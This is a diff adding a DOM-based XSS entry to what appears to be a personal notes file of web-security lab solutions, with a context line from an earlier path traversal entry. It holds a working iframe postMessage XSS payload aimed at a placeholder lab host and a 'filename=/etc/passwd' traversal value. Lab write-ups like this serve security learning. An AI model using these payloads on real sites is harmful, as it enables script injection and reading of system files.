@@ -37,3 +37,16 @@ filename=/etc/passwd
 ```
 
 ---
+
+## DOM-based XSS
+
+### DOM XSS using web messages
+
+**Methodology:** Page has an `addEventListener()` for web messages that sinks into the DOM; host an iframe on the exploit server that `postMessage()`s an XSS payload to it.
+
+**Payload(s):**
+```
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/" onload="this.contentWindow.postMessage('<img src=1 onerror=print()>','*')">
+```
+
+---
